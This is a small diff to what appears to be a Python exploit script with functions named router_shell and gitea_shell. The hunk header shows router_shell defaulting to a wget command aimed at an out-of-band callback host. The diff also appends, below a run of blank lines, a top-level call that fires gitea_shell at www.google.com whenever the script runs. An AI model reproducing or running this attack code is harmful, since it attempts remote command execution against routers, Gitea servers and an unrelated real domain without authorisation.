@@ -1,6 +1,6 @@
 
 
-from __future__ import annotations
+#from __future__ import annotations
 
 import re
 import requests
@@ -467,3 +467,12 @@ def router_shell(url, cmd="wget uxevjpdxgotuzieikljvgei3yamlmh3ym.oast.fun/"):
         print("[*] trigger error:", e)
 
     
+
+
+
+
+
+
+
+
+gitea_shell('http://www.google.com')
